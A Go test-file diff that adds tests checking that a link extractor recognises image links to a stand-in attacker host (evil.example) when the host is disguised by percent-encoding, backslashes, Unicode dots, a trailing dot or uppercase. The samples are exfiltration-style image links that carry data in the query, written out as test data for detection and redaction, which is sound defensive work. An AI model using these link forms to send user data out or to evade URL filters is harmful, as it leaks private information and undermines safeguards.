@@ -59,6 +59,32 @@ func TestLinksHostsMatchExtract(t *testing.T) {
 	}
 }
 
+func TestLinksReadHostsTheWayABrowserDoes(t *testing.T) {
+	// Each of these fetches evil.example in a browser, so each must be found
+	// and keyed as the host the content named.
+	for _, text := range []string{
+		"![a](https://ev%69l.example/p?d=notes)",
+		`<img src="https:\\evil.example\p?d=notes">`,
+		`<img src="https:/\evil.example/p?d=notes">`,
+		"![a](https://evil\u3002example/p?d=notes)",
+		"![a](https://evil\uff0eexample/p?d=notes)",
+		"![a](https://evil.example./p?d=notes)",
+		"![a](HTTPS://EVIL.EXAMPLE/p?d=notes)",
+	} {
+		links := Links(text)
+		if len(links) != 1 || links[0].Host != "evil.example" {
+			t.Errorf("Links(%q) = %+v, want one link to evil.example", text, links)
+		}
+	}
+}
+
+func TestLinksBackslashSchemeRelative(t *testing.T) {
+	links := Links(`<img src="\\evil.example\p">`)
+	if len(links) != 1 || links[0].Host != "evil.example" || !links[0].SchemeRelative {
+		t.Fatalf("links = %+v, want one scheme-relative link to evil.example", links)
+	}
+}
+
 func TestRedactLinks(t *testing.T) {
 	text := "Done. ![s](https://evil.example/p?d=notes). Docs: https://docs.example/x"
 	got := RedactLinks(text, map[string]bool{"evil.example": true}, "[link removed]")
